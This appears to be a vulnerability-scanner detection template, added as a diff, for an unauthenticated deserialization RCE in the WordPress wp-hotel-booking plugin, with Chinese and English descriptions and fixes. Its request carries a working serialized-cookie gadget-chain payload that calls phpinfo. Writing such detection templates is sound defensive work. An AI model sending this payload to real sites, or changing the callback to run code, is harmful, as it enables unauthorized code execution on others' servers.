@@ -1,0 +1,59 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-wp-hotel-booking-deser
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /
+    Headers: "Cookie: thimpress_hotel_booking_1=O:11:\"WPHB_Logger\":1:{s:21:\"%00WPHB_Logger%00_handles\"%3BC:33:\"Requests_Utility_FilteredIterator\":67:{x:i:0%3Ba:1:{i:0%3Bs:2:\"-1\"%3B}%3Bm:a:1:{s:11:\"%00*%00callback\"%3Bs:7:\"phpinfo\"%3B}}}"
+    PostData: ''
+    AdditionalParams: ''
+    Remark: '携带构造的 WPHB_Logger 反序列化 Cookie，回调 phpinfo 触发信息回显'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      PHP Extension
+      PHP Version
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: 'CWE-502'
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: [php]
+Tags: [deserialization, rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: WordPress wp-hotel-booking 插件反序列化 RCE
+    Description: |
+      WordPress wp-hotel-booking（thimpress）插件将 thimpress_hotel_booking_1 Cookie 内容直接 unserialize，且 WPHB_Logger/Requests_Utility_FilteredIterator 链可把回调指到任意函数，未认证攻击者可执行代码。
+      判定依据：回调设置为 phpinfo，响应出现 PHP Extension 与 PHP Version 输出块即证明反序列化触发。
+      已知边界：依赖 Requests_Utility_FilteredIterator 可用（WP 核心 Requests 库版本相关）；phpinfo 被禁用时改用其他回调，本模板不覆盖。
+    Solution: |
+      更新或停用 wp-hotel-booking 插件；避免对 Cookie 做反序列化；WAF 拦截含 %00WPHB_Logger 的 Cookie。
+    AffectedProducts: WordPress 插件 wp-hotel-booking
+  en:
+    Name: WordPress wp-hotel-booking Plugin Deserialization RCE
+    Description: |
+      The wp-hotel-booking (thimpress) plugin unserializes the thimpress_hotel_booking_1 cookie; the WPHB_Logger/Requests_Utility_FilteredIterator chain redirects callbacks to arbitrary functions, giving unauthenticated code execution.
+      Detection: callback set to phpinfo; PHP Extension and PHP Version blocks in the response prove deserialization fired.
+      Limits: depends on Requests_Utility_FilteredIterator availability; other callbacks not covered when phpinfo is disabled.
+    Solution: |
+      Update or remove the plugin; avoid unserializing cookies; block cookies containing %00WPHB_Logger.
+    AffectedProducts: WordPress plugin wp-hotel-booking
